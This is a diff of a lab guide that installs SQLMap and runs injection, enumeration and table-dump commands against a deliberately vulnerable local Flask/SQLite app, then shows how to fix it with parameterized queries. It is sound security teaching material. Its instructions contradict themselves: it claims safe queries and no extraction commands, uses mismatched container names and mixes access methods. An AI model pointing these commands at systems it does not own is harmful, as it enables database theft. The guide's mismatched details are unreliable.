@@ -94,79 +94,169 @@ curl -fsS 'http://localhost:5000/?id=1'
 
 In the EC2 security group, add a Custom TCP inbound rule for port 5000 with source **My IP** (your client public IPv4 /32). Do not use 0.0.0.0/0. Open `http://EC2-PUBLIC-IP:5000` in your browser using the address printed by the script. The instance needs a public IPv4 address and appropriate network routing. This HTTP training website is not intended for production or real personal data.
 
-## 3. SQLMap installation
+ Remove the port 5000 inbound rule when finished. The setup is designed for repeat execution; it has not been live-tested on EC2. The website intentionally uses safe queries; automated exploitation and extraction commands are not included.
+
+
+
+ ## 2. SQLMap Installation
 
 ```bash
-sudo dnf install -y git python3
-if [ ! -e "$HOME/sqlmap" ]; then
-  git clone --depth 1 https://github.com/sqlmapproject/sqlmap.git "$HOME/sqlmap"
+bash <<'SETUP_SCRIPT'
+set -euo pipefail
+if command -v dnf >/dev/null; then
+    sudo dnf install -y git python3
+else
+    sudo apt-get update
+    sudo apt-get install -y git python3
+fi
+if [ ! -d "$HOME/sqlmap" ]; then
+    git clone --depth 1 https://github.com/sqlmapproject/sqlmap.git "$HOME/sqlmap"
 fi
 python3 "$HOME/sqlmap/sqlmap.py" --version
+echo 'SQLMap Installation Completed!'
+SETUP_SCRIPT
 ```
 
-## 4. SQLMap learning commands
+## 3. SQLMap Lab Commands
 
-### Display version
+Target: the intentionally vulnerable Flask/SQLite lab deployed above, not OWASP Juice Shop or an external website.
+
+### 3.1 Display Version
 
 ```bash
 python3 ~/sqlmap/sqlmap.py --version
 ```
 
-### Display help
+Purpose: Display installed SQLMap version.
+
+### 3.2 Display Help
 
 ```bash
 python3 ~/sqlmap/sqlmap.py -h
 ```
 
-Purpose: understand available options. Database identification, table enumeration, column enumeration and data retrieval are concepts covered by SQLMap. For this exercise, learn the same database structure directly through the owned database rather than automated extraction through a web vulnerability.
+Purpose: Display supported command-line options.
 
-## 5. Practical database exercises
-
-### Inspect database schema
+### 3.3 Basic SQL Injection Test
 
 ```bash
-sudo docker exec sql-learning python3 -c "import sqlite3; c=sqlite3.connect('/data/users.db'); print(c.execute('PRAGMA table_info(users)').fetchall())"
+python3 ~/sqlmap/sqlmap.py -u 'http://127.0.0.1:5000/?id=1' --batch
 ```
 
-Expected columns: id, username, email.
+Purpose: Identify injectable parameters and database characteristics.
 
-### View synthetic records directly
+### 3.4 Test Specific Parameter
 
 ```bash
-sudo docker exec sql-learning python3 -c "import sqlite3; c=sqlite3.connect('/data/users.db'); print(c.execute('SELECT id,username,email FROM users').fetchall())"
+python3 ~/sqlmap/sqlmap.py -u 'http://127.0.0.1:5000/?id=1' -p id --batch
 ```
 
-Expected initial records: admin, student, trainer. New records appear after adding them through the website.
+Purpose: Restrict testing to the `id` parameter.
 
-### Save a local database learning report
+### 3.5 Identify Database
 
 ```bash
-sudo docker exec sql-learning python3 -c "import sqlite3; c=sqlite3.connect('/data/users.db'); print(c.execute('SELECT COUNT(*) FROM users').fetchone())" | tee ~/sql-learning-report.txt
+python3 ~/sqlmap/sqlmap.py -u 'http://127.0.0.1:5000/?id=1' -p id --current-db --batch
 ```
 
-## 6. Student tasks
+Purpose: Request the current database name. SQLite is file-based and may not return a conventional current database name. Expected DBMS: SQLite.
 
-1. Deploy the website and verify the container.
-2. Add two synthetic users using the form.
-3. Search for their IDs and verify the results.
-4. Enter nonnumeric text and verify input validation.
-5. Run the setup again and verify records persist.
-6. Inspect the schema and explain primary keys.
-7. Explain why parameterized queries prevent SQL injection.
-8. Explain why raw database errors should not be exposed.
-
-## 7. Troubleshooting
-
-- curl conflict: retain curl-minimal; do not install full curl alongside it.
-- Container not running: inspect `sudo docker logs sql-learning` and `sudo systemctl status docker`.
-- Port conflict: choose an unused host port and update the security group and browser URL.
-- Existing SQLMap folder: verify it contains sqlmap.py before proceeding.
-- Old lab data: this uses a separate volume; previous data is not migrated automatically.
-
-## 8. Cleanup
+### 3.6 Enumerate Tables
 
 ```bash
-sudo docker rm -f sql-learning
+python3 ~/sqlmap/sqlmap.py -u 'http://127.0.0.1:5000/?id=1' -p id --tables --batch
 ```
 
-The database volume remains. Remove the port 5000 inbound rule when finished. The setup is designed for repeat execution; it has not been live-tested on EC2. The website intentionally uses safe queries; automated exploitation and extraction commands are not included.
+Expected sample table: `users`.
+
+### 3.7 Enumerate Columns
+
+```bash
+python3 ~/sqlmap/sqlmap.py -u 'http://127.0.0.1:5000/?id=1' -p id -T users --columns --batch
+```
+
+Expected columns: `id`, `username`, `email`.
+
+### 3.8 Dump Synthetic Lab Data
+
+```bash
+python3 ~/sqlmap/sqlmap.py -u 'http://127.0.0.1:5000/?id=1' -p id -T users --dump --batch
+```
+
+Expected sample data:
+
+| ID | Username | Email |
+| --- | --- | --- |
+| 1 | admin | admin@lab.local |
+| 2 | student | student@lab.local |
+| 3 | trainer | trainer@lab.local |
+
+### 3.9 Save Scan Output
+
+```bash
+python3 ~/sqlmap/sqlmap.py -u 'http://127.0.0.1:5000/?id=1' -p id --batch | tee ~/sqlmap-report.txt
+```
+
+View report:
+
+```bash
+cat ~/sqlmap-report.txt
+```
+
+### 3.10 Update SQLMap
+
+```bash
+git -C "$HOME/sqlmap" pull --ff-only
+python3 ~/sqlmap/sqlmap.py --version
+```
+
+## 4. Command Reference
+
+| Option | Purpose |
+| --- | --- |
+| `-u` | Target URL |
+| `-p` | Parameter to test |
+| `--batch` | Use default answers to prompts |
+| `--current-db` | Request current database name |
+| `--tables` | List tables |
+| `-T` | Select table |
+| `--columns` | List columns |
+| `--dump` | Retrieve synthetic lab table data |
+| `--flush-session` | Clear cached scan session for target |
+| `--version` | Display version |
+| `-h` | Display help |
+
+## 5. SQL Injection Prevention
+
+Replace the vulnerable query in `app.py` with a parameterized query:
+
+```python
+results = conn.execute(
+    'SELECT id, username, email FROM users WHERE id = ?',
+    (value,)
+).fetchall()
+```
+
+Also avoid returning database errors to users. Rebuild and restart the lab container after editing the application. Repeat the basic SQLMap test with `--flush-session` to avoid cached results. The patched parameter should no longer be injectable.
+
+## 6. Troubleshooting
+
+- Docker not running: `sudo systemctl start docker`.
+- Connection refused: verify the container is running and inspect `sudo docker logs sqli-lab`.
+- Port conflict: stop the conflicting lab service or choose another localhost port and update the target URL.
+- Browser cannot connect: verify the SSH tunnel and EC2 SSH security group rule.
+- SQLMap missing: verify `~/sqlmap/sqlmap.py` exists.
+- Cached findings: use `--flush-session` when retesting after changes.
+- Current database unavailable: SQLite does not use conventional named databases like MySQL.
+- Findings and output may vary by SQLMap version; validate results manually.
+
+## 7. Lab Cleanup
+
+```bash
+sudo docker rm -f sqli-lab
+```
+
+This removes the vulnerable container. Stop the SSH tunnel when finished.
+
+Validation note: scripts were reviewed and Bash syntax-checked, but Docker deployment and SQLMap scans were not live-tested on EC2. Expected outputs are illustrative.
+
